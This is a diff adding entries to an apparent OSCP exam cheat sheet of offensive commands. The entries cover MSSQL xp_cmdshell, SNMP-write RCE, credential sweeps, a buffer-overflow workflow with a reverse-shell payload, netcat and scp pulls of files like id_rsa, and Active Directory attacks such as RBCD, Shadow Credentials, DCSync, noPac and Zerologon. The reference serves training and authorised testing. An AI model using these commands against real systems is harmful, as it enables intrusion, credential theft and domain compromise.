@@ -6,20 +6,20 @@ A searchable reference of the offensive techniques that recur across the OSCP / 
 
 **How to use:** jump to a phase below, or just `Ctrl-F` / use GitHub's file search for a keyword (`nmap`, `smb`, `kerberoast`, `suid` …) — every technique is tagged, so a search for a tool name surfaces each place it's used.
 
-*111 techniques · generated 2026-11-29*
+*128 techniques · generated 2026-11-29*
 
 ## Contents
 
 - [Recon](#recon) (3)
-- [Enumeration](#enumeration) (25)
+- [Enumeration](#enumeration) (29)
 - [Web Exploitation](#web-exploitation) (18)
-- [Finding & Modifying Exploits](#finding--modifying-exploits) (4)
+- [Finding & Modifying Exploits](#finding--modifying-exploits) (5)
 - [Access & Shells](#access--shells) (9)
-- [File Transfers](#file-transfers) (4)
-- [Password Attacks](#password-attacks) (5)
+- [File Transfers](#file-transfers) (6)
+- [Password Attacks](#password-attacks) (6)
 - [Linux Privesc](#linux-privesc) (13)
 - [Windows Privesc](#windows-privesc) (11)
-- [Active Directory](#active-directory) (11)
+- [Active Directory](#active-directory) (20)
 - [Pivoting & Tunneling](#pivoting--tunneling) (8)
 
 
@@ -420,6 +420,66 @@ gobuster dns -d box.htb -r $IP -w /usr/share/seclists/Discovery/DNS/subdomains-t
 
 **Why:** When a zone transfer is refused, brute the names instead. Different from vhost fuzzing: this resolves actual DNS records (and can reveal internal hosts the DNS server knows about).
 
+### MSSQL linked servers & impersonation
+`tags:` mssql, linked-server, impersonation, database, rce, lateral-movement
+
+```bash
+SQL> SELECT srvname FROM master..sysservers;                 -- find linked servers
+SQL> EXEC ('sp_configure ''xp_cmdshell'',1; RECONFIGURE; EXEC xp_cmdshell ''whoami''') AT [LINKED\SRV];
+SQL> EXECUTE AS LOGIN = 'sa'; SELECT SYSTEM_USER;             -- impersonate if you have IMPERSONATE
+```
+
+- `sysservers / linked server` — this DB can run queries on another DB server
+- `EXEC (...) AT [LINKED]` — run commands (incl. xp_cmdshell) on the linked box
+- `EXECUTE AS LOGIN = 'sa'` — escalate to sysadmin when you hold IMPERSONATE on it
+
+**Why:** MSSQL often trusts other MSSQL servers. Hop across linked servers - frequently landing in a higher-privileged (sysadmin) context on the next hop - and run xp_cmdshell there.
+
+### SNMP write (rw community to RCE)
+`tags:` snmp, snmpset, rce, enumeration, udp, net-snmp
+
+```bash
+snmpwalk -v2c -c public $IP nsExtendObjects      # is NET-SNMP EXTEND present?
+# with a READ-WRITE community string, register and run a command via the EXTEND MIB:
+snmpset -v2c -c <rw-community> $IP ...nsExtend... s /bin/sh ...   # runs as the snmpd user (often root)
+```
+
+- `rw community` — a writable string (not just 'public') is the prerequisite
+- `NET-SNMP EXTEND MIB` — lets you define a command the agent will execute
+- `runs as snmpd` — usually root - straight to a privileged RCE
+
+**Why:** SNMP isn't only read-only recon. A writable community plus the NET-SNMP EXTEND feature lets you register a command the agent runs for you - commonly as root.
+
+### Authenticated LDAP / domain dump
+`tags:` ldapdomaindump, ldap, active-directory, nxc, enumeration, credentials
+
+```bash
+ldapdomaindump -u 'box.htb\user' -p pass $IP -o loot/
+nxc ldap $IP -u user -p pass --users --groups
+nxc ldap $IP -u user -p pass --users | grep -i 'description\|pwd'
+```
+
+- `ldapdomaindump` — dump users/groups/computers/policies to HTML+JSON+grep files
+- `one credential` — all of this unlocks the moment you have any valid domain login
+- `description fields` — admins still hide passwords here - always read them
+
+**Why:** The fastest full map of the domain once you hold a single credential: every user, group, computer and the password policy, in files you can grep offline.
+
+### SMB sessions & where you're admin
+`tags:` nxc, crackmapexec, smb, sessions, loggedon, lateral-movement
+
+```bash
+nxc smb $IP -u user -p pass --sessions --loggedon-users
+nxc smb targets.txt -u user -p pass            # '(Pwn3d!)' = local admin there
+nxc smb targets.txt -u user -H <NTLM> --shares
+```
+
+- `--loggedon-users` — who is active on a host (whose creds you could steal there)
+- `sweep a target list` — nxc prints (Pwn3d!) on every host your creds are local admin
+- `-H <NTLM>` — sweep with a hash instead of a password
+
+**Why:** Point your one credential at the whole subnet: nxc tells you exactly which hosts you're already local admin on, and which have privileged users logged in to harvest.
+
 
 ## Web Exploitation
 
@@ -756,6 +816,30 @@ msfvenom -p java/jsp_shell_reverse_tcp LHOST=10.10.14.x LPORT=443 -f war -o s.wa
 
 **Gotcha:** Add '-e'/'-b' only if bad characters are a real problem - on OSCP most shells don't need an encoder, and encoders get flagged as 'just run metasploit' thinking.
 
+### Windows stack buffer overflow (PEN-200 workflow)
+`tags:` buffer-overflow, bof, eip, mona, msfvenom, exploit-dev
+
+```bash
+# 1) fuzz until the service crashes, 2) find the offset to EIP:
+msf-pattern_create -l 3000
+msf-pattern_offset -l 3000 -q <EIP_value>
+# 3) confirm EIP control; 4) map bad chars, 5) find a JMP ESP:
+!mona bytearray -b "\x00"
+!mona jmp -r esp -cpb "\x00"
+# 6) shellcode (msfvenom shellcode is allowed - this is NOT the Metasploit box):
+msfvenom -p windows/shell_reverse_tcp LHOST=10.10.14.x LPORT=443 -b "\x00" -f python
+# payload = "A"*offset + <JMP ESP addr, little-endian> + "\x90"*16 + shellcode
+```
+
+- `pattern_create/offset` — cyclic pattern -> exact bytes until you overwrite EIP
+- `mona bytearray / -cpb` — compare memory to find bad chars, then pick a clean JMP ESP
+- `JMP ESP` — a static address that jumps into your shellcode on the stack
+- `-b "\x00"` — exclude bad chars from the shellcode
+
+**Why:** The classic exploit-dev pipeline that still appears in PEN-200: fuzz, find the offset, control EIP, clear bad chars, redirect to a JMP ESP, land shellcode.
+
+**Gotcha:** Identify ALL bad chars before choosing the JMP ESP address and generating shellcode - one missed bad char mangles your return address or payload and the exploit silently fails.
+
 
 ## Access & Shells
 
@@ -979,6 +1063,36 @@ echo '<blob>' | base64 -d > secret.kdbx
 
 **Why:** When there's no route for a file transfer at all, your shell is still a text channel. Encode, paste, decode. Verify with md5sum on both ends for binaries.
 
+### SCP / SFTP over SSH
+`tags:` scp, sftp, ssh, file-transfer, keys
+
+```bash
+scp file.txt user@$IP:/tmp/            # push to target
+scp user@$IP:/home/user/id_rsa ./       # pull from target
+scp -i key.pem loot.tar user@$IP:/tmp/  # with a key
+```
+
+- `scp local remote` — copy over SSH, either direction
+- `-i key` — use a private key you've looted
+- `encrypted` — blends in and won't be mangled like base64 paste
+
+**Why:** The cleanest transfer when you have SSH creds or a key - reliable for binaries, works both ways, and leaves normal-looking SSH traffic.
+
+### netcat file transfer
+`tags:` netcat, nc, file-transfer, offline, tcp
+
+```bash
+# receiver (you):  nc -lvnp 443 > out.bin
+# sender (target):  nc 10.10.14.x 443 < file.bin
+# verify:           md5sum out.bin  (compare both ends)
+```
+
+- `nc -lvnp > file` — listen and write whatever arrives to a file
+- `nc host port < file` — stream a file over the connection
+- `md5sum` — confirm the binary survived intact
+
+**Why:** When there's no HTTP or SMB and all you have is netcat, pipe the file over a raw TCP connection. Always checksum both ends for binaries.
+
 
 ## Password Attacks
 
@@ -1056,6 +1170,20 @@ nxc smb $IP -u admin -p looted_pass --local-auth
 - `--local-auth` — authenticate against the local SAM, not the domain
 
 **Why:** Spraying (one password, many users) is safe against lockout policies; brute-forcing one user isn't. Always re-test looted creds against every host - reuse is everywhere.
+
+### Hashcat mask & rule attacks
+`tags:` hashcat, mask, rules, cracking, password
+
+```bash
+hashcat -m 1000 hash.txt -a 3 '?u?l?l?l?l?d?d?d?s'         # mask: known pattern
+hashcat -m 1000 hash.txt rockyou.txt -r rules/OneRuleToRuleThemAll.rule
+```
+
+- `-a 3 (mask)` — build candidates from a pattern: ?u upper ?l lower ?d digit ?s symbol
+- `-r <rule>` — mutate each wordlist word (capitalise, append years, leet)
+- `when rockyou fails` — target a known policy, e.g. Season+Year! -> ?u?l?l?l?l?d?d?d?s
+
+**Why:** Straight wordlists miss policy-shaped passwords. A mask cracks a known pattern fast; a big rule file (OneRule) expands a wordlist to cover the common mutations people actually use.
 
 
 ## Linux Privesc
@@ -1585,6 +1713,146 @@ List all Kerberoastable Accounts / Find AS-REP Roastable Users
 - `DCSync / Kerberoastable` — pre-built queries that name the next target
 
 **Why:** BloodHound's value is the pre-canned analytics: they convert thousands of ACLs into 'compromise this account next'. Always mark owned nodes so the paths start from reality.
+
+### Unconstrained delegation + coercion
+`tags:` unconstrained-delegation, active-directory, tgt, rubeus, printerbug, coerce
+
+```bash
+findDelegation.py box.htb/user:pass -dc-ip $IP        # locate unconstrained hosts
+# on the compromised unconstrained host, capture incoming TGTs:
+Rubeus.exe monitor /interval:5 /nowrap
+# force the DC to authenticate to you, so DC$'s TGT lands in the cache:
+printerbug.py box.htb/user:pass@$IP 10.10.14.x
+```
+
+- `unconstrained` — the host caches the full TGT of anyone who authenticates to it
+- `Rubeus monitor` — watch for and extract those TGTs (you need admin on the host)
+- `printerbug / PetitPotam` — coerce the DC to auth to you -> you capture DC$'s TGT
+
+**Why:** A host trusted for unconstrained delegation plus a coercion gadget equals domain compromise: force the DC to authenticate, grab its machine-account TGT, then pass-the-ticket into a DCSync.
+
+### Constrained delegation (S4U)
+`tags:` constrained-delegation, active-directory, s4u, getst, impersonate, kerberos
+
+```bash
+# account has msDS-AllowedToDelegateTo set for an SPN:
+getST.py -spn cifs/dc.box.htb -impersonate administrator box.htb/svc:pass -dc-ip $IP
+export KRB5CCNAME=administrator.ccache
+psexec.py -k -no-pass box.htb/administrator@dc.box.htb
+```
+
+- `msDS-AllowedToDelegateTo` — the account may delegate to a specific service
+- `-impersonate administrator` — S4U2Self+S4U2Proxy forge a ticket AS admin to that SPN
+- `swap the SPN service` — cifs -> host/ldap often works, widening what you can reach
+
+**Why:** Control an account configured for constrained delegation and you can request a service ticket as any user - including Domain Admin - to the allowed service.
+
+### Resource-based constrained delegation (RBCD)
+`tags:` rbcd, active-directory, delegation, machine-account, getst, acl
+
+```bash
+# you have GenericWrite/GenericAll over TARGET$ and can add a machine (MAQ>0):
+addcomputer.py -computer-name 'EVIL$' -computer-pass 'P@ss123' box.htb/user:pass -dc-ip $IP
+rbcd.py -delegate-from 'EVIL$' -delegate-to 'TARGET$' -action write box.htb/user:pass
+getST.py -spn cifs/target.box.htb -impersonate administrator 'box.htb/EVIL$:P@ss123'
+```
+
+- `write over a computer object` — lets you set who may act on its behalf
+- `add EVIL$` — MachineAccountQuota (default 10) lets any user add a computer
+- `msDS-AllowedToActOnBehalf...` — point it at EVIL$, then S4U impersonate admin to TARGET
+
+**Why:** Write access over a computer object is full compromise of that computer: configure RBCD so a machine account you control can impersonate the admin to it.
+
+### Shadow Credentials
+`tags:` shadow-credentials, active-directory, certipy, pkinit, keycredlink, acl
+
+```bash
+# GenericWrite/GenericAll over a user or computer, with ADCS/PKINIT present:
+certipy-ad shadow auto -u user@box.htb -p pass -account victim -dc-ip $IP
+# (adds a key to msDS-KeyCredentialLink, PKINITs as 'victim', returns their NT hash)
+```
+
+- `msDS-KeyCredentialLink` — a writable attribute holding public keys for PKINIT
+- `shadow auto` — add key -> authenticate with it -> recover the NT hash
+- `needs PKINIT/ADCS` — the domain must support certificate logon
+
+**Why:** The modern way to cash in a write right over an account: instead of resetting the password (noisy, locks the real user out), add a key credential and PKINIT as them to get their hash.
+
+### ACL abuse: GenericAll / GenericWrite over a user
+`tags:` acl, genericall, genericwrite, active-directory, targeted-kerberoast, bloodyad
+
+```bash
+# GenericAll -> reset the password:
+net rpc password 'victim' 'NewP@ss1' -U 'box.htb/user%pass' -S $IP
+bloodyAD -u user -p pass -d box.htb --host $IP set password victim 'NewP@ss1'
+# GenericWrite -> set a fake SPN, Kerberoast, unset (no password change):
+targetedKerberoast.py -u user -p pass -d box.htb --dc-ip $IP
+```
+
+- `GenericAll` — full control - simplest is to reset their password
+- `GenericWrite` — write attributes - set a servicePrincipalName and Kerberoast them
+- `targetedKerberoast` — automates set-SPN -> roast -> clean up
+
+**Why:** BloodHound's most common winning edge. GenericAll = reset and log in as them; GenericWrite = roast them offline without touching their password (stealthier).
+
+### WriteDACL to self-granted DCSync
+`tags:` writedacl, dcsync, active-directory, dacledit, secretsdump, acl
+
+```bash
+dacledit.py -action write -rights DCSync -principal user -target-dn 'DC=box,DC=htb' box.htb/user:pass -dc-ip $IP
+secretsdump.py box.htb/user:pass@$IP -just-dc-ntlm
+```
+
+- `WriteDacl on the domain object` — you can edit the domain's own ACL
+- `grant -rights DCSync` — give your user replication rights
+- `secretsdump` — then replicate every hash, including krbtgt and Administrator
+
+**Why:** WriteDacl over the domain head is game over: grant yourself the replication rights and DCSync the whole domain.
+
+### noPac (CVE-2021-42278/42287)
+`tags:` nopac, active-directory, cve, sam-spoofing, domain-admin, machineaccountquota
+
+```bash
+noPac.py box.htb/user:pass -dc-ip $IP -dc-host DC01 --impersonate administrator -shell
+```
+
+- `needs MAQ > 0` — any user who can add a machine account
+- `sAMAccountName spoofing` — rename your machine to look like the DC, confuse the KDC
+- `--impersonate administrator` — end up with a SYSTEM shell on the DC
+
+**Why:** On unpatched DCs this takes any authenticated domain user straight to Domain Admin by abusing how the KDC resolves a spoofed machine-account name.
+
+### Zerologon (CVE-2020-1472)
+`tags:` zerologon, active-directory, cve, netlogon, domain-admin, dangerous
+
+```bash
+# CHECK FIRST (test script only reports, doesn't change anything):
+zerologon_tester.py DC01 $IP
+# exploit sets the DC machine password to empty, then DCSync:
+secretsdump.py -just-dc -no-pass 'box.htb/DC01$'@$IP
+```
+
+- `Netlogon crypto flaw` — set the DC$ password to empty, unauthenticated
+- `-no-pass DC01$` — then DCSync using the now-empty machine account
+- `restore afterward` — put the original machine password back or AD breaks
+
+**Why:** Unauthenticated instant domain takeover on unpatched DCs.
+
+**Gotcha:** It ZEROES the DC's machine password and can break the domain controller's AD trust. On a lab/exam, exploit only when needed and restore the original password immediately (reset DC$).
+
+### LAPS password read
+`tags:` laps, active-directory, local-admin, ldap, nxc
+
+```bash
+nxc ldap $IP -u user -p pass -M laps
+pyLAPS.py --action get -d box.htb -u user -p pass --dc $IP
+```
+
+- `ms-Mcs-AdmPwd` — LAPS stores each machine's local admin password in LDAP, in clear
+- `read rights` — a delegated group can often read it for many machines
+- `-M laps` — nxc pulls every LAPS password you're allowed to see
+
+**Why:** If your account (or a group it's in) can read LAPS, you get local administrator on every machine it covers - a fast lateral sweep across the domain.
 
 
 ## Pivoting & Tunneling
